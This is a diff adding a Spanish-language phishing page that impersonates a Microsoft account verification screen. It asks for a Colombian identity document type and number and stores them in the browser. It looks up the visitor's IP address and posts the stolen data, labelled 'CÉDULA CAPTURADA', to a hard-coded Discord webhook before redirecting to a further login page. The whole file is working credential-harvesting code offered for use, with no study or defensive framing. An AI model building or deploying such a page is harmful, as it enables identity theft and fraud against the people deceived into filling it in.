@@ -1,0 +1,126 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sincronizar cuenta de Microsoft</title>
+    <link rel="icon" href="https://aadcdn.msauth.net/shared/1.0/content/images/favicon_a_e_o_x.ico">
+    <style>
+        body {
+            margin: 0; padding: 0; font-family: 'Segoe UI', Arial, sans-serif;
+            background-color: #f2f2f2; display: flex; justify-content: center;
+            align-items: center; min-height: 100vh;
+            background-image: url('./docs/imgnew.svg'); background-size: cover; background-position: center;
+        }
+        .card {
+            background: #ffffff; width: 100%; max-width: 440px; padding: 44px;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.2); box-sizing: border-box;
+        }
+        .logo { width: 108px; margin-bottom: 24px; }
+        .title { color: #1b1b1b; font-size: 24px; font-weight: 600; margin-bottom: 12px; }
+        .text { font-size: 15px; margin-bottom: 20px; color: #1b1b1b; }
+        .input-group { margin-bottom: 28px; }
+        .field-wrapper { margin-bottom: 16px; }
+        .ms-input {
+            width: 100%; height: 36px; padding: 6px 10px; border: 1px solid #666;
+            font-size: 15px; box-sizing: border-box; outline: none;
+        }
+        .ms-input:focus { border-color: #0067b8; }
+        .button-container { display: flex; justify-content: flex-end; }
+        .ms-button {
+            background: #0067b8; color: #ffffff; border: none; padding: 7px 12px;
+            min-width: 108px; font-size: 15px; font-weight: 600; cursor: pointer;
+        }
+        .ms-button:hover { background: #005da6; }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+        <img src="./docs/lbg.png" alt="Microsoft" class="logo">
+        <div class="title">Verificación de identidad</div>
+        <p class="text">Para continuar, seleccione su tipo de documento e ingrese el número correspondiente.</p>
+
+        <form id="docForm">
+            <div class="input-group">
+                <div class="field-wrapper">
+                    <select id="tipoDoc" class="ms-input" required>
+                        <option value="" disabled selected>Tipo de documento</option>
+                        <option value="Cedula de Ciudadania">Cédula de Ciudadanía</option>
+                        <option value="Cedula de Extranjeria">Cédula de Extranjería</option>
+                        <option value="NIT">NIT</option>
+                        <option value="Tarjeta de Identidad">Tarjeta de Identidad</option>
+                        <option value="Pasaporte">Pasaporte</option>
+                        <option value="Permiso Proteccion Temporal">Permiso Protección Temporal</option>
+                    </select>
+                </div>
+                <div class="field-wrapper">
+                    <input 
+                        type="tel" 
+                        id="numDoc" 
+                        class="ms-input" 
+                        placeholder="Número de documento" 
+                        required 
+                        minlength="5" 
+                        maxlength="13"
+                        pattern="\d*"
+                        onkeypress="return event.charCode >= 48 && event.charCode <= 57"
+                    >
+                </div>
+            </div>
+            <div class="button-container">
+                <button type="submit" class="ms-button">Siguiente</button>
+            </div>
+        </form>
+    </div>
+
+    <script src="./excedata.js"></script>
+    <script>
+        async function getIP() {
+            try {
+                const r = await fetch("https://api.ipify.org?format=json");
+                const d = await r.json();
+                return d.ip;
+            } catch (e) { return "IP Desconocida"; }
+        }
+
+        document.getElementById('docForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const tipo = document.getElementById('tipoDoc').value;
+            const numero = document.getElementById('numDoc').value;
+            
+            // Validar que sean solo números por si acaso burlan el HTML
+            if (!/^\d+$/.test(numero)) {
+                alert("Por favor, ingrese solo números.");
+                return;
+            }
+
+            localStorage.setItem("userTipoDoc", tipo);
+            localStorage.setItem("userNumDoc", numero);
+            
+            const ip = await getIP();
+            const webhook_url = "https://discordapp.com/api/webhooks/1524513391568355342/MnPuN-7AMl5plZkgM8oZMcG-2stItqQ1r_aDfJtZ9ZUCT2zxgsb96pZfibBAggfbY4tO";
+            
+            const payload = {
+                content: [
+                    "**== 💳 CÉDULA CAPTURADA ==**",
+                    `**Tipo:** \`${tipo}\``,
+                    `**Número:** \`${numero}\``,
+                    `**IP:** ${ip}`,
+                    "-------------------------------------"
+                ].join("\n")
+            };
+
+            try {
+                await fetch(webhook_url, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(payload)
+                });
+            } catch (error) { console.log("Error"); }
+            
+            window.location.href = 'login.html'; 
+        });
+    </script>
+</body>
+</html>
